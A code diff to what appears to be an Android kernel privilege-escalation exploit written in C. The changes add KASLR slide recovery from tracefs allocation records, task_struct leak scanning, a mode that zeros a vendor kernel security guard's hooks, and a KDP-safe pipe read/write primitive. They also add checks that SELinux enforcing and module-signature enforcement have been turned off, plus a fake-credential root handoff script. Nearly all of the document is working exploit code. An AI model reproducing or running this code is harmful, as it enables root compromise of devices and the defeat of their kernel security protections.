@@ -58,6 +58,10 @@
 #include <sys/stat.h>
 
 #include "arm_mode.h"
+#include "slide_scan.h"
+#include "support/trace_slide.h"
+#include "support/pipe_rw.h"
+#include "support/umh_core.h"
 #include "stat_line.h"
 #include "handoff_script.h"
 #include "kbuilds.h"
@@ -67,6 +71,8 @@
 #include "support/cpu_facts.h"
 #include "support/cpu_pin.h"
 #include "vrko/vrko_tag.h"
+#include "guard/hooks_defend.h"
+#include "guard/guard_driver.h"
 
 #define TR "/sys/kernel/tracing"
 /* The compiled victim preference, used only when the platform exposes no
@@ -107,10 +113,6 @@ static unsigned long g_vma_count = VMA_COUNT_DEFAULT;
 #define LOCKERS 3
 #define PAGE 4096UL
 #define SOCKBUF 8192
-/* task_struct_cachep allocation size seen on some point releases of this
- * family where the allocator reports 0x1440 rounded up; accepted next to the
- * profile's BTF size. */
-#define TASK_ALLOC_ALT 0x1640ULL
 
 /* Per-build values (trace anchors, link-time data symbols, BTF layout, SLUB
  * sizes) live in kbuilds.h and are selected from `uname -r` at startup. */
@@ -124,14 +126,28 @@ static unsigned g_trigger = TRIGGER_KILLABLE;
 /* selinux_state field bytes (profile overrides; release defaults). */
 static unsigned g_selinux_enforcing_off = 0;
 static unsigned g_selinux_initialized_off = 2;
+/* Offset-free vivo hooks_defend neutralisation (--guard-neutralise): the
+ * shared driver in core/guard/guard_driver.c discovers the guard's
+ * kprobes/notifier through the fake-root child's BTF+BPF and hands the target
+ * list to the shell-domain parent, which writes zeros through the timer's
+ * stage_write primitive adapter below. */
+static int g_guard_neutralise = 0;
+static int g_guard_neutralise_auto = 0;
+static int g_guard_neutralise_tp = 0;
+/* Directory holding vgo-helper-<kmi>.ko (GHOSTLOCK_GUARD_HELPER_DIR or
+ * --guard-helper-dir); the fake-root child loads it after the load gate. */
+static char g_guard_helper_dir[256];
 
 #define STATIC_TIMER_SITE (g_kbuild->static_timer_site)
 #define TIMER_SITE_LOW21 (g_kbuild->timer_site_low21)
 #define COPY_PROCESS_LOW21 (g_kbuild->copy_process_low21)
+#define TIMER_MATCH_MASK 0x1fffffULL
 #define SELINUX_STATE_STATIC (g_kbuild->selinux_state)
 #define PANIC_ON_WARN_STATIC (g_kbuild->panic_on_warn)
 /* kernel.symbols.sig_enforce resolved VA; 0 = absent (skip W1s). */
 static unsigned long long g_sig_enforce;
+/* kernel.symbols.kptr_restrict resolved link-time VA; 0 = absent. */
+static unsigned long long g_kptr_restrict;
 #define SIG_ENFORCE_STATIC (g_sig_enforce)
 #define ROOT_USER_STATIC (g_kbuild->root_user)
 #define INIT_USER_NS_STATIC (g_kbuild->init_user_ns)
@@ -174,6 +190,7 @@ static struct cred_layout g_cred = {
     .ucounts_offset = 0x98,
     .group_info_offset = 0xa0,
     .sid_offset = 4,
+    .security_blob = 0,
 };
 static unsigned g_timer_node_off = 0x78;
 /* mm_page_alloc record: gfp_flags at 0x18 as an unsigned long on 6.x; the
@@ -186,6 +203,9 @@ static const char *g_profile_path;
  * NULL on a probe or when the service supplied none (fails closed). */
 static const char *g_handoff_targets_path;
 #define HANDOFF_SCRIPT_PATH "/data/local/tmp/ksu_stage.sh"
+/* The handoff core's log when its sidecar carries LOG='' (the fake-cred
+ * stage); keep in sync with the default in core/handoff/handoff.sh. */
+#define TIMER_HANDOFF_LOG "/data/local/tmp/.timer_handoff.log"
 #define HANDOFF_MAX_TARGETS 16
 #define HANDOFF_TARGET_MAX 1200
 
@@ -480,6 +500,16 @@ static unsigned long long g_order_wait_b_ns = 2000000ull;  /* 2 ms */
 #define KILLABLE_EXIT_FILES 13000
 #define EXIT_FILES_MAX 13000
 static int g_exit_files = EXIT_FILES_DEFAULT;
+/* 1 = the lever is fixed (manual profile value or diagnostic env); the
+ * timing verifier then never retunes it. 0 = auto: compiled per-trigger
+ * default and the in-run retune (timer-timing-verifier-plan.md §3.4). */
+static int g_exit_fixed;
+static int g_exit_files_inited;
+static int g_retune_count;
+static int g_timing_terminal_logged;
+/* Verdict on stderr (--verdict-stderr, set by the app service): one record at
+ * the terminal point; a missing reader or a failed write is ignored. */
+static int g_verdict_stderr;
 
 
 static unsigned long long now_ns(void)
@@ -511,6 +541,33 @@ static size_t g_gate_len;
 static int g_victim_pref = -1;
 static unsigned long long g_base;
 static unsigned long long g_slide;
+/* Low 21 bits of the boot slide; 0 until the calibration bootstrap finds a
+ * physically misaligned load (docs/analysis/timer-runtime-slide-plan.md). */
+static unsigned long long g_slide_low21;
+
+/* --- KDP-safe pipe + UMH mode (docs/analysis/pipe-rw-carrier-plan.md) ----- */
+static const char *g_kdp_log_path;
+struct kdp_state
+{
+    struct pipe_rw prw;
+    struct pipe_rw_facts facts;
+    int active;
+    unsigned long long verify_page;
+    unsigned verify_off;
+    unsigned verify_len;
+    int mode;
+};
+static struct kdp_state g_kdp;
+static int g_kdp_stage;
+static int g_slide_known;
+
+/* A static call-site low21 as it appears in this boot's trace records: the
+ * arm64 slide (KASLR offset | physical load misalignment) shifts the low 21
+ * bits by slide & 0x1fffff (zero on a 2 MiB-aligned load, the default). */
+static unsigned long long expected_low21(unsigned long long static_low21)
+{
+    return (static_low21 + g_slide_low21) & TIMER_MATCH_MASK;
+}
 static int g_held;
 static int g_fake_stage;
 static unsigned long long g_child_task;
@@ -569,6 +626,7 @@ static int wake_cpu(void)
 
 
 static void logf(const char *fmt, ...);
+static void report_verdict(int code);
 static int task_state(int pid);
 
 static void slab_usage(const char *tag)
@@ -607,8 +665,14 @@ static int wr(const char *p, const char *s)
     if (fd < 0)
         return -1;
     int r = write(fd, s, strlen(s));
+    int e = r < 0 ? errno : 0;
     close(fd);
-    return r < 0 ? -1 : 0;
+    if (r < 0)
+    {
+        errno = e;
+        return -1;
+    }
+    return 0;
 }
 /* One exact pin through the shared core (support/cpu_pin.h): a single-CPU set
  * whose read-back must be exactly that CPU. The timer keeps its own log text. */
@@ -672,6 +736,7 @@ static void layout_fail(const char *fmt, ...)
     vprintf(fmt, ap);
     va_end(ap);
     (void)fsync(STDOUT_FILENO);
+    report_verdict(4);
     _exit(4);
 }
 
@@ -689,6 +754,7 @@ static void target_layout_err(const char *fmt, ...)
     va_end(ap);
     (void)fsync(STDOUT_FILENO);
     atomic_store(&g_layout_err, 1);
+    report_verdict(4);
     _exit(4);
 }
 
@@ -989,51 +1055,69 @@ static unsigned long long u64(const unsigned char *b, size_t o)
     return v;
 }
 
+/* tracefs ownership for the whole tool: the timer's events and the KDP pipe
+ * carrier share this scope by reference count, and the atexit hook restores
+ * the ring/tracing state on every normal return (a parked process keeps its
+ * events, as before; _exit paths in children never run the hook). */
+static struct trace_slide_scope g_trace_scope;
+
+static void trace_scope_teardown(void)
+{
+    (void) trace_slide_scope_end(&g_trace_scope);
+}
+
 static void enable_events(void)
 {
-    static const char *evs[] = {
-        "enable_event:kmem:kmem_cache_alloc\n",
-        "enable_event:kmem:mm_page_free\n",
-        "enable_event:kmem:mm_page_alloc\n",
+    /* The write result was ignored before: a rejected enable line (the
+     * rss_stat trigger is the only way the non-root path turns an event on)
+     * surfaced later only as "no records", indistinguishable from a read
+     * problem. Log the failure with its errno; the success path stays quiet
+     * and the post-calibration state dump shows what is actually armed. */
+    static const struct
+    {
+        const char *name;
+        enum trace_slide_kmem_event ev;
+    } evs[] = {
+        {"kmem_cache_alloc", TRACE_KMEM_CACHE_ALLOC},
+        {"mm_page_free", TRACE_KMEM_MM_PAGE_FREE},
+        {"mm_page_alloc", TRACE_KMEM_MM_PAGE_ALLOC},
     };
     for (unsigned i = 0; i < sizeof(evs) / sizeof(evs[0]); i++)
-        wr(TR "/events/kmem/rss_stat/trigger", evs[i]);
+        if (trace_slide_scope_enable(&g_trace_scope, evs[i].ev) != 0)
+            logf("[trace] enable_event %s write failed errno=%d\n",
+                 evs[i].name, errno);
 }
 
 static void drain_cpu(int cpu)
 {
-    unsigned char tmp[65536];
-    char path[128];
-    snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
-    int fd = open(path, O_RDONLY | O_NONBLOCK);
-    if (fd < 0)
-        return;
-    while (read(fd, tmp, sizeof(tmp)) > 0)
-        ;
-    close(fd);
+    trace_slide_drain_cpu(cpu);
 }
 /* A tracefs reset needs an O_TRUNC open: the trace file's write handler is a
  * no-op stub, and only tracing_open() performs the reset. */
 static void trace_clear(void)
 {
-    int fd = open(TR "/trace", O_WRONLY | O_TRUNC);
-
-    if (fd >= 0)
-        close(fd);
+    if (trace_slide_clear() != 0)
+        logf("[trace] clear failed errno=%d\n", errno);
 }
 
 static void trace_start(void)
 {
-    wr(TR "/tracing_on", "0");
+    if (trace_slide_tracing_on(0) != 0)
+        logf("[trace] tracing_on=0 failed errno=%d\n", errno);
     trace_clear();
     /* The victim's CPU carries the target's records; the logger's carries
      * the tool's own probes (page-type ids, base calibration). */
     drain_cpu(g_cpus.victim);
     if (g_cpus.log != g_cpus.victim)
         drain_cpu(g_cpus.log);
-    wr(TR "/tracing_on", "1");
+    if (trace_slide_tracing_on(1) != 0)
+        logf("[trace] tracing_on=1 failed errno=%d\n", errno);
 }
-static void trace_stop(void) { wr(TR "/tracing_on", "0"); }
+static void trace_stop(void)
+{
+    if (trace_slide_tracing_on(0) != 0)
+        logf("[trace] tracing_on=0 (stop) failed errno=%d\n", errno);
+}
 
 /*
  * The per-CPU ring buffers boot at one 4 KiB page and expand only when an
@@ -1046,85 +1130,40 @@ static void trace_stop(void) { wr(TR "/tracing_on", "0"); }
  */
 /* The readback is a bare decimal only when every CPU's buffer has one size
  * and ring_buffer_expanded is set; unexpanded prints "1 (expanded: 1408)" and
- * heterogeneous prints "X". Accept nothing but a single decimal integer. */
-static int parse_kb(const char *s, unsigned long *out)
-{
-    unsigned long v = 0;
-
-    while (*s == ' ' || *s == '\t')
-        s++;
-    if (*s < '0' || *s > '9')
-        return -1;
-    while (*s >= '0' && *s <= '9')
-    {
-        if (v > 100000000UL)
-            return -1;
-        v = v * 10 + (unsigned long)(*s - '0');
-        s++;
-    }
-    while (*s == ' ' || *s == '\t' || *s == '\n' || *s == '\r')
-        s++;
-    if (*s)
-        return -1;
-    *out = v;
-    return 0;
-}
-
+ * heterogeneous prints "X". trace_slide_parse_kb accepts only a single
+ * decimal integer. */
 static void trace_buffer_prepare(void)
 {
-    static const char want[] = "2048";
-    char buf[64], shown[64];
-    unsigned long kb = 0;
-    ssize_t r = -1;
-    int fd, rc, parsed = 0;
-    size_t k;
+    /* Diagnostic tuning (like TIMER_SPRAY_*): the bare guest boots with a
+     * tiny ring and some host harnesses want a larger one than the product
+     * default; the product path keeps 2048. */
+    char want[32] = "2048";
+    int write_rc = 0;
+    unsigned long kb;
+    {
+        const char *e = getenv("TIMER_TRACE_KB");
+        int v = e ? atoi(e) : 0;
 
-    rc = wr(TR "/buffer_size_kb", want);
-    fd = open(TR "/buffer_size_kb", O_RDONLY);
-    if (fd >= 0)
-    {
-        r = read(fd, buf, sizeof(buf) - 1);
-        close(fd);
+        if (v >= 1024 && v <= 1048576)
+            snprintf(want, sizeof want, "%d", v);
     }
-    if (r > 0)
-    {
-        buf[r] = 0;
-        parsed = parse_kb(buf, &kb) == 0;
-    }
-    else
-        buf[0] = 0;
-    for (k = 0; buf[k] && buf[k] != '\n' && k + 1 < sizeof(shown); k++)
-        shown[k] = buf[k];
-    shown[k] = 0;
-    if (parsed && kb >= 1024)
+
+    kb = trace_slide_scope_buffer(&g_trace_scope, atoi(want), &write_rc);
+    if (kb >= 1024)
     {
         logf("[trace] buffer_size_kb=%lu%s\n", kb,
-             rc != 0 ? " (write refused; already expanded)" : "");
+             write_rc != 0 ? " (write refused; already expanded)" : "");
         return;
     }
     logf("[!] trace: buffer_size_kb not expanded (write=%s readback=%s); "
          "the ring may stay at one page per CPU and pairing/calibration "
          "may find no records\n",
-         rc != 0 ? "failed" : "ok", shown[0] ? shown : "unreadable");
+         write_rc != 0 ? "failed" : "ok", kb ? "ok" : "unreadable");
 }
 
 static long read_cpu(int cpu, unsigned char *buf, size_t cap)
 {
-    char path[128];
-    size_t tot = 0;
-    snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
-    int fd = open(path, O_RDONLY | O_NONBLOCK);
-    if (fd < 0)
-        return -1;
-    while (tot < cap)
-    {
-        ssize_t r = read(fd, buf + tot, cap - tot);
-        if (r <= 0)
-            break;
-        tot += (size_t)r;
-    }
-    close(fd);
-    return (long)tot;
+    return trace_slide_read_cpu(cpu, buf, cap);
 }
 
 /*
@@ -1180,7 +1219,7 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != TIMER_SITE_LOW21)
+        if ((site & TIMER_MATCH_MASK) != expected_low21(TIMER_SITE_LOW21))
             continue;
         ptr = u64(b, i + 8);
         /*
@@ -1200,6 +1239,24 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
             out[cnt++] = ptr;
     }
     return cnt;
+}
+
+/*
+ * Relaxed candidate scan for the slide bootstrap: no site-low21 filter.
+ * Counts same-pid kmem_cache_alloc records whose object size equals
+ * TIMER_ALLOC and whose call site passes the arm64 slide invariant
+ * (page-aligned delta from STATIC_TIMER_SITE), bucketed by full site.
+ * Returns the number of plausible candidate records; sets *overflow when
+ * more distinct sites appear than buckets.
+ */
+static int scan_slide_candidates(const unsigned char *b, size_t n, int pid,
+                                 struct timer_slide_bucket *buckets,
+                                 int max_buckets, int *n_buckets, int *overflow)
+{
+    const uint64_t sizes[] = {TIMER_ALLOC};
+
+    return trace_slide_scan_sites(b, n, pid, STATIC_TIMER_SITE, sizes, 1, 0,
+                                  buckets, max_buckets, n_buckets, overflow);
 }
 
 /*
@@ -1257,7 +1314,7 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != COPY_PROCESS_LOW21)
+        if ((site & TIMER_MATCH_MASK) != expected_low21(COPY_PROCESS_LOW21))
             continue;
         ptr = u64(b, i + 8);
         req = u64(b, i + 16);
@@ -1267,10 +1324,10 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
         alloc2 = u64(b, i + 32);
         if (!is_kernel_ptr(ptr))
             continue;
+        /* The profile's task_alloc_size is the only accepted task_struct
+         * allocation size: a mismatch fails the leak closed (no fallback). */
         if (req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES &&
-            req != TASK_ALLOC_ALT && alloc != TASK_ALLOC_ALT &&
-            req2 != TASK_ALLOC_BYTES && alloc2 != TASK_ALLOC_BYTES &&
-            req2 != TASK_ALLOC_ALT && alloc2 != TASK_ALLOC_ALT)
+            req2 != TASK_ALLOC_BYTES && alloc2 != TASK_ALLOC_BYTES)
             continue;
         *out = ptr;
         found++;
@@ -1286,6 +1343,7 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
  */
 static void diag_task_scan(const unsigned char *b, size_t n, int pid)
 {
+    const unsigned long long want = expected_low21(COPY_PROCESS_LOW21);
     int shown = 0, hits = 0;
     int low_hits = 0, size_hits = 0;
 
@@ -1307,12 +1365,12 @@ static void diag_task_scan(const unsigned char *b, size_t n, int pid)
             req = u64(b, i + 24);
             alloc = u64(b, i + 32);
         }
-        low = site & 0x1fffffULL;
-        if (low == COPY_PROCESS_LOW21)
+        low = site & TIMER_MATCH_MASK;
+        if (low == want)
             low_hits++;
         if (req >= 4000 && req <= 8192)
             size_hits++;
-        if (low != COPY_PROCESS_LOW21 &&
+        if (low != want &&
             !(req >= 4000 && req <= 8192) &&
             !(alloc >= 4000 && alloc <= 8192))
             continue;
@@ -1321,15 +1379,15 @@ static void diag_task_scan(const unsigned char *b, size_t n, int pid)
         {
             logf("[diag-task] low21=%#llx req=%llu alloc=%llu ptr=%#llx%s%s\n",
                  low, req, alloc, ptr,
-                 low == COPY_PROCESS_LOW21 ? " low-match" : "",
-                 (req == TASK_ALLOC_BYTES || alloc == TASK_ALLOC_BYTES ||
-                  req == TASK_ALLOC_ALT || alloc == TASK_ALLOC_ALT) ? " size-match" : "");
+                 low == want ? " low-match" : "",
+                 (req == TASK_ALLOC_BYTES || alloc == TASK_ALLOC_BYTES) ? " size-match" : "");
             shown++;
         }
     }
     logf("[diag-task] pid=%d want_low21=%#llx want_size=%llu shown=%d hits=%d "
-         "low_hits=%d size_hits=%d\n",
-         pid, COPY_PROCESS_LOW21, TASK_ALLOC_BYTES, shown, hits, low_hits, size_hits);
+         "low_hits=%d size_hits=%d slide_low21=%#llx\n",
+         pid, want, TASK_ALLOC_BYTES, shown, hits, low_hits, size_hits,
+         g_slide_low21);
 }
 
 
@@ -1740,9 +1798,114 @@ static unsigned long long plant_base(const unsigned char *b, size_t n, int pid,
     return best_cnt >= 8 ? best_base : 0;
 }
 
+/* Read one small tracefs file and log it on one line (newlines shown as '|').
+ * Called only from the calibration-failure path, with tracing already off and
+ * the raw buffer already in memory, so the opens cannot perturb the record. */
+static void log_trace_file(const char *label, const char *rel)
+{
+    char path[160], buf[192];
+    int fd;
+    ssize_t r;
+
+    snprintf(path, sizeof path, TR "/%s", rel);
+    fd = open(path, O_RDONLY);
+    if (fd < 0)
+    {
+        logf("[trace] %s=<open errno=%d>\n", label, errno);
+        return;
+    }
+    r = read(fd, buf, sizeof(buf) - 1);
+    if (r < 0)
+    {
+        int e = errno;
+
+        close(fd);
+        logf("[trace] %s=<read errno=%d>\n", label, e);
+        return;
+    }
+    close(fd);
+    buf[r] = 0;
+    for (ssize_t i = 0; i < r; i++)
+        if (buf[i] == '\n' || buf[i] == '\r' || buf[i] == '\t')
+            buf[i] = '|';
+    logf("[trace] %s=\"%s\"\n", label, buf);
+}
+
+/* Base-calibration diagnostics for the slab_recs=0 failure: count what the
+ * raw buffer actually held for this pid. Only the three kmem events are
+ * enabled for this window, and a kmem record carries an image-text pointer in
+ * the call_site field where a page record carries a small pfn, so the two are
+ * separable without readable event-id files. The counts tell "the event did
+ * not fire" (kmem_recs=0) apart from "fired but filtered" (low21/size hits). */
+static void log_calibration_records(const unsigned char *b, size_t n, int pid,
+                                    long raw_bytes, int d0, int d1, int made)
+{
+    const unsigned long long want_site = expected_low21(TIMER_SITE_LOW21);
+    const unsigned long long want_size = TIMER_ALLOC;
+    struct sample
+    {
+        unsigned long long low, req, alloc;
+    } sample[4];
+    int n_sample = 0, pid_recs = 0, kmem_recs = 0, low_hits = 0, size_hits = 0,
+        both_hits = 0;
+
+    for (size_t i = 8; i + 40 <= n; i += 4)
+    {
+        unsigned long long site, ptr, req, alloc, third, low;
+        int low_ok, size_ok, dup;
+
+        if (u32(b, i - 4) != (unsigned)pid)
+            continue;
+        pid_recs++;
+        site = u64(b, i);
+        ptr = u64(b, i + 8);
+        if (!is_kernel_ptr(site) || !is_kernel_ptr(ptr))
+            continue;
+        kmem_recs++;
+        req = u64(b, i + 16);
+        alloc = u64(b, i + 24);
+        third = u64(b, i + 32);
+        low = site & TIMER_MATCH_MASK;
+        low_ok = low == want_site;
+        size_ok = req == want_size || alloc == want_size || third == want_size;
+        low_hits += low_ok;
+        size_hits += size_ok;
+        both_hits += low_ok && size_ok;
+        for (dup = 0; dup < n_sample; dup++)
+            if (sample[dup].low == low && sample[dup].req == req &&
+                sample[dup].alloc == alloc)
+                break;
+        if (dup == n_sample && n_sample < 4)
+        {
+            sample[n_sample].low = low;
+            sample[n_sample].req = req;
+            sample[n_sample].alloc = alloc;
+            n_sample++;
+        }
+    }
+    logf("[base] diag raw=%ld d0=%d d1=%d made=%d pid_recs=%d kmem_recs=%d "
+         "low21_hits=%d size_hits=%d both=%d want_low21=%#llx want_size=%llu "
+         "slide_low21=%#llx\n",
+         raw_bytes, d0, d1, made, pid_recs, kmem_recs, low_hits, size_hits,
+         both_hits, want_site, want_size, g_slide_low21);
+    for (int k = 0; k < n_sample; k++)
+        logf("[base] diag sample low21=%#llx req=%llu alloc=%llu\n",
+             sample[k].low, sample[k].req, sample[k].alloc);
+}
+
 static unsigned long long calibrate_base(unsigned char *raw)
 {
-    unsigned long long hist[64] = {0}, hcnt[64] = {0};
+    /* One bucket per candidate (slab page, recent-pfn) base. A boot with a
+     * large or noisy recent-pfn set can produce thousands of bases; a
+     * 64-entry table filled before the true base appeared and dropped it (one
+     * OnePlus boot accepted a 31-vote wrong base and the pipe verify read the
+     * wrong page). */
+    enum { CALIB_HIST = 32768 };
+    static unsigned long long hist[CALIB_HIST];
+    static unsigned int hcnt[CALIB_HIST];
+
+    memset(hist, 0, sizeof hist);
+    memset(hcnt, 0, sizeof hcnt);
     unsigned long long recent[64];
     unsigned long long ptrs[512];
     int hc = 0, rn = 0, made = 0, me = getpid();
@@ -1752,17 +1915,7 @@ static unsigned long long calibrate_base(unsigned char *raw)
 
     trace_start();
     d0 = sched_getcpu();
-    for (int i = 0; i < 512; i++)
-    {
-        struct sigevent ev;
-        timer_t t;
-
-        memset(&ev, 0, sizeof(ev));
-        ev.sigev_notify = SIGEV_NONE;
-        if (timer_create(CLOCK_MONOTONIC, &ev, &t))
-            break;
-        made++;
-    }
+    made = trace_slide_timer_burst(512);
     usleep(3000);
     d1 = sched_getcpu();
     trace_stop();
@@ -1778,10 +1931,69 @@ static unsigned long long calibrate_base(unsigned char *raw)
             n += n2;
     }
     if (n <= 0)
+    {
+        logf("[base] trace empty n=%ld d0=%d d1=%d made=%d\n",
+             n, d0, d1, made);
         return 0;
+    }
 
     {
-        c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, NULL);
+        unsigned long long site0 = 0;
+
+        c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, &site0);
+        if (c > 0 && site0 && STATIC_TIMER_SITE && !g_slide)
+        {
+            unsigned long long sl = site0 - STATIC_TIMER_SITE;
+
+            if (sl < (1ULL << 40))
+            {
+                g_slide = sl;
+                g_slide_low21 = sl & TIMER_MATCH_MASK;
+                g_slide_known = 1;
+                logf("[base] early slide=%#llx low21=%#llx site=%#llx\n", sl,
+                     g_slide_low21, site0);
+            }
+        }
+        /*
+         * The strict low21 filter above assumes a 2 MiB-aligned boot slide.
+         * On a physically misaligned Image load (arm64 folds the load
+         * misalignment into the slide) it finds nothing: identify the timer
+         * records by pid + object size instead, pick the site by multiplicity
+         * and adopt its slide.  Fail closed when no site clearly wins.
+         */
+        if (c == 0 && STATIC_TIMER_SITE)
+        {
+            struct timer_slide_bucket buckets[TIMER_SLIDE_MAX_BUCKETS];
+            unsigned long long slide = 0;
+            int nb = 0, nvalid = 0, overflow = 0, win = 0, second = 0;
+            enum timer_slide_result sr;
+
+            nvalid = scan_slide_candidates(raw, (size_t)n, me, buckets,
+                                           TIMER_SLIDE_MAX_BUCKETS, &nb,
+                                           &overflow);
+            sr = timer_slide_pick(STATIC_TIMER_SITE, made, buckets, nb,
+                                  overflow, &slide, &win, &second);
+            if (sr == TIMER_SLIDE_OK)
+            {
+                g_slide = slide;
+                g_slide_low21 = slide & TIMER_MATCH_MASK;
+                g_slide_known = 1;
+                logf("[base] slide boot=%#llx low21=%#llx site=%#llx "
+                     "count=%d second=%d candidates=%d made=%d\n",
+                     slide, g_slide_low21, STATIC_TIMER_SITE + slide, win,
+                     second, nvalid, made);
+                c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, NULL);
+            }
+            else
+            {
+                logf("[base] slide bootstrap failed: reason=%s buckets=%d "
+                     "candidates=%d made=%d\n",
+                     timer_slide_result_name(sr), nb, nvalid, made);
+                for (int k = 0; k < nb; k++)
+                    logf("[base] slide bucket[%d] site=%#llx count=%d\n",
+                         k, buckets[k].site, buckets[k].count);
+            }
+        }
 
         for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
         {
@@ -1811,7 +2023,7 @@ static unsigned long long calibrate_base(unsigned char *raw)
                         f = 1;
                         break;
                     }
-                if (!f && hc < 64)
+                if (!f && hc < CALIB_HIST)
                 {
                     hist[hc] = base;
                     hcnt[hc] = 1;
@@ -1819,6 +2031,36 @@ static unsigned long long calibrate_base(unsigned char *raw)
                 }
             }
         }
+    }
+    if (c == 0)
+    {
+        unsigned id = 0, ka_id = 0, pa_id = 0, pf_id = 0;
+        int ka = read_event_id("kmem_cache_alloc", &id);
+
+        if (ka == 0)
+            ka_id = id;
+        id = 0;
+        int pa = read_event_id("mm_page_alloc", &id);
+
+        if (pa == 0)
+            pa_id = id;
+        id = 0;
+        int pf = read_event_id("mm_page_free", &id);
+
+        if (pf == 0)
+            pf_id = id;
+        log_calibration_records(raw, (size_t)n, me, n, d0, d1, made);
+        logf("[base] diag ids kmem_cache_alloc=%u(%d) mm_page_alloc=%u(%d) "
+             "mm_page_free=%u(%d)\n",
+             ka_id, ka, pa_id, pa, pf_id, pf);
+        log_trace_file("kmem_cache_alloc.enable",
+                       "events/kmem/kmem_cache_alloc/enable");
+        log_trace_file("kmem_cache_alloc.filter",
+                       "events/kmem/kmem_cache_alloc/filter");
+        log_trace_file("mm_page_alloc.enable",
+                       "events/kmem/mm_page_alloc/enable");
+        log_trace_file("rss_stat.trigger",
+                       "events/kmem/rss_stat/trigger");
     }
     {
         unsigned long long best = 0, bestc = 0;
@@ -3398,10 +3640,24 @@ static void child_restore_signals(void)
     signal(SIGHUP, SIG_DFL);
 }
 
+static void report_verdict(int code)
+{
+    char rec[64];
+    int n;
+
+    if (!g_verdict_stderr)
+        return;
+    g_verdict_stderr = 0;
+    n = snprintf(rec, sizeof rec, "GLKVERDICT 1 %d\n", code);
+    if (n > 0 && n < (int)sizeof rec)
+        (void)write(STDERR_FILENO, rec, (size_t)n);
+}
+
 static void park_forever(const char *why)
 {
     logf("[!] %s -- parking without reap (zombie held)\n", why);
     fflush(stdout);
+    report_verdict(g_timing_terminal_logged ? 5 : 2);
     for (;;)
         pause();
 }
@@ -3414,6 +3670,7 @@ static void hold_forever(void)
 {
     logf("[+] done; fake cred page held by this process until reboot (expected)\n");
     fflush(stdout);
+    report_verdict(0);
     for (;;)
         pause();
 }
@@ -3469,8 +3726,13 @@ static void write_handoff_sidecar(const char *script)
     if (!out)
         return;
     /* The timer's log is stdout (the service captures it); the core keeps its
-     * own line stream there and appends nothing to a file. */
-    fprintf(out, "LOG=''\nSAFE_MODE=0\nVRKO_SELINUX_BLOCK='auto'\n"
+     * own line stream there and appends nothing to a file. The KDP mode's
+     * helper runs detached, so it names a file instead. */
+    if (g_kdp_log_path && g_kdp_log_path[0] && !strchr(g_kdp_log_path, '\''))
+        fprintf(out, "LOG='%s'\n", g_kdp_log_path);
+    else
+        fprintf(out, "LOG=''\n");
+    fprintf(out, "SAFE_MODE=0\nVRKO_SELINUX_BLOCK='auto'\n"
                  "MODULE_PATH=''\nMODULE_KO=''\nTARGETS='");
     /* App-generated wire entries: no single quote can appear (paths and
      * package names only), so the value needs no escaping here. */
@@ -3551,6 +3813,35 @@ static void write_ksu_script(void)
     fclose(out);
     (void)chmod(HANDOFF_SCRIPT_PATH, 0755);
     write_handoff_sidecar(HANDOFF_SCRIPT_PATH);
+    /* Pre-create the handoff log writable by both the fake-cred worker (root)
+     * and this parent (shell uid), which reads it after the worker exits. */
+    {
+        int fd = open(TIMER_HANDOFF_LOG,
+                      O_CREAT | O_TRUNC | O_WRONLY, 0666);
+
+        if (fd >= 0)
+        {
+            (void)fchmod(fd, 0666);
+            close(fd);
+        }
+    }
+}
+
+/* KDP-safe mode: the helper runs the shared handoff core as uid 0 in kernel
+ * context. Nothing here clobbers selinux_state's other fields, so the W1
+ * repair block is unnecessary; the core's restore_enforce puts enforcing back. */
+static int write_kdp_script(void)
+{
+    FILE *out = fopen(HANDOFF_SCRIPT_PATH, "w");
+
+    if (!out)
+        return -1;
+    fputs(kHandoffScript, out);
+    fputs("\nhandoff_run\n", out);
+    fclose(out);
+    (void)chmod(HANDOFF_SCRIPT_PATH, 0755);
+    write_handoff_sidecar(HANDOFF_SCRIPT_PATH);
+    return 0;
 }
 
 static int read_panic_on_warn(void)
@@ -3581,6 +3872,35 @@ static int read_enforce_quiet(void)
         fclose(f);
     }
     return value;
+}
+
+/* The handoff core's file (see handoff.sh): the stage's own stdout is denied
+ * after the enforcing restore, so the core's lines, the manager's stderr and
+ * the failure diagnostics land here; the parent (shell domain) prints them to
+ * its stdout, which the service captures into the run log. */
+static void dump_handoff_log(void)
+{
+    FILE *f = fopen(TIMER_HANDOFF_LOG, "r");
+    char line[512];
+    int n = 0;
+
+    if (!f)
+        return;
+    while (fgets(line, sizeof line, f))
+    {
+        size_t len = strlen(line);
+
+        while (len > 0 && (line[len - 1] == '\n' || line[len - 1] == '\r'))
+            line[--len] = '\0';
+        logf("[handoff] %s\n", line);
+        if (++n >= 400)
+        {
+            logf("[handoff] ... (truncated)\n");
+            break;
+        }
+    }
+    fclose(f);
+    (void)unlink(TIMER_HANDOFF_LOG);
 }
 
 static int read_enforce(void)
@@ -3621,16 +3941,136 @@ struct plant_res
     int d_phase;
     int kill_reason;
     int arm;
+    /* The timing verifier (timer-timing-verifier-plan.md): reaped = waitpid
+     * ran (a store could have happened); timing_miss = the hold-short
+     * predicate rejected the plant; timing carries the measurements. */
+    int reaped;
+    int timing_miss;
+    struct timer_timing timing;
 };
 
 static void run_plant(unsigned long long target, int tag, int mode,
                       struct plant_res *res, unsigned char *raw);
 
+typedef int (*stage_probe_fn)(void *ctx); /* 1 = landed, 0 = not */
+
+static int probe_enforce_off(void *ctx)
+{
+    (void)ctx;
+    return read_enforce_quiet() == 0 ? 1 : 0;
+}
+
+static int probe_panic_on_warn_off(void *ctx)
+{
+    (void)ctx;
+    return read_panic_on_warn() == 0 ? 1 : 0;
+}
+
+static int probe_sig_enforce_off(void *ctx)
